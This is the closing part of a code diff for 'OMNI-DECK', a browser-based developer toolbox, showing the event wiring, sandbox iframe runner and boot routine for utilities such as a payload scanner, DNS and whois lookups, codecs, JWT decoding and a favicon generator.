+    sbUrl = URL.createObjectURL(new Blob([code], { type: 'text/html' }));
+    frame.src = sbUrl;
+    toast('deployed to sandbox');
+  }
+
+  function sbClear() {
+    $('#code-in').value = '';
+    var frame = $('#sb-frame');
+    if (sbUrl) { URL.revokeObjectURL(sbUrl); sbUrl = null; }
+    frame.removeAttribute('src');
+  }
+
+  /* =========================================================
+     wiring
+     ========================================================= */
+  document.addEventListener('click', function (e) {
+    var copyBtn = e.target.closest('[data-copy]');
+    if (copyBtn) {
+      var target = $(copyBtn.dataset.copy);
+      if (!target) return;
+      var text = 'value' in target ? target.value : target.textContent;
+      copyText(text).then(function () { toast('copied'); }).catch(function () { toast('copy failed', true); });
+      return;
+    }
+
+    var btn = e.target.closest('[data-act]');
+    if (!btn) return;
+    var act = btn.dataset.act;
+
+    switch (act) {
+      case 'scan': scanPayload(); break;
+      case 'samples':
+        $('#vuln-in').value = SAMPLES[Math.floor(Math.random() * SAMPLES.length)];
+        scanPayload();
+        break;
+      case 'clear-vuln':
+        $('#vuln-in').value = '';
+        clearNode($('#vuln-out'));
+        log($('#vuln-out'), '// System Ready...', 'dim');
+        break;
+      case 'posture': posture(); break;
+      case 'dns': resolveDns(); break;
+      case 'ws': wsToggle(); break;
+      case 'ws-send': wsSend(); break;
+      case 'ws-clear': clearNode($('#ws-out')); break;
+      case 'ip': traceIp(); break;
+      case 'whois': whois(); break;
+      case 'minify': runMinify(); break;
+      case 'rename': rename(); break;
+      case 'b64e':
+        try { codecOut(b64encode($('#codec-in').value)); } catch (err) { codecOut(errMsg(err), 'bad'); }
+        break;
+      case 'b64d':
+        try { codecOut(b64decode($('#codec-in').value)); } catch (err) { codecOut('invalid base64', 'bad'); }
+        break;
+      case 'urle': codecOut(encodeURIComponent($('#codec-in').value)); break;
+      case 'urld':
+        try { codecOut(decodeURIComponent($('#codec-in').value)); } catch (err) { codecOut('invalid URL encoding', 'bad'); }
+        break;
+      case 'hash': sha256(); break;
+      case 'jwt': decodeJwt(); break;
+      case 'uuid': genUuid(); break;
+      case 'secret': genSecret(); break;
+      case 'rem2px': remToPx(); break;
+      case 'ls-set': lsSet(); break;
+      case 'ls-export': lsExport(); break;
+      case 'ls-import': lsImport(); break;
+      case 'ls-clear':
+        if (confirm('Delete every localStorage key for this origin?')) { localStorage.clear(); lsRender(); }
+        break;
+      case 'fav-dl': {
+        var png = $('#fav-pre').dataset.png;
+        if (!png) { toast('nothing to download', true); break; }
+        var a = document.createElement('a');
+        a.href = png;
+        a.download = 'favicon.png';
+        a.click();
+        break;
+      }
+      case 'fav-copy':
+        copyText('<link rel="icon" type="image/png" href="favicon.png">')
+          .then(function () { toast('link tag copied'); });
+        break;
+      case 'sb-run': sbRun(); break;
+      case 'sb-clear': sbClear(); break;
+    }
+  });
+
+  $('#vuln-in').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter' && (e.ctrlKey || e.metaKey)) { e.preventDefault(); scanPayload(); }
+  });
+  $('#posture-in').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter') posture();
+  });
+  $('#dns-in').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter') resolveDns();
+  });
+  $('#ip-in').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter') traceIp();
+  });
+  $('#who-in').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter') whois();
+  });
+  $('#ws-in').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter') wsToggle();
+  });
+  $('#ws-msg').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter') wsSend();
+  });
+
+  $('#md-in').addEventListener('input', renderMD);
+  $('#unit-px').addEventListener('input', pxToRem);
+  $('#unit-base').addEventListener('input', function () { pxToRem(); remToPx(); });
+  $('#unit-rem-in').addEventListener('input', remToPx);
+  $('#clr-hex').addEventListener('input', genPalette);
+  $('#clr-seed').addEventListener('input', function () {
+    $('#clr-hex').value = $('#clr-seed').value;
+    genPalette();
+  });
+  ['#fav-e', '#fav-bg', '#fav-fg'].forEach(function (sel) {
+    $(sel).addEventListener('input', genFavicon);
+  });
+  $('#sb-tpl').addEventListener('change', function () {
+    var t = TEMPLATES[this.value];
+    if (t) $('#code-in').value = t;
+  });
+
+  window.addEventListener('beforeunload', function () {
+    if (ws) { try { ws.close(); } catch (e) { /* ignore */ } }
+  });
+
+  /* =========================================================
+     boot
+     ========================================================= */
+  (function boot() {
+    var hash = location.hash.slice(1);
+    showMod(MODS.indexOf(hash) !== -1 ? hash : 'm-vuln');
+
+    $('#md-in').value = '# OMNI-DECK\n\n**v2** hardened build.\n\n- offline payload lint\n- DNS over HTTPS\n- `sandbox` isolated runtime\n\n> all transforms run locally.';
+    renderMD();
+
+    genPalette();
+    genFavicon();
+    lsRender();
+    rename();
+    pxToRem();
+
+    $('#code-in').value = TEMPLATES.blank;
+    sbRun();
+  })();
+})();
+</script>
 </body>
 </html>
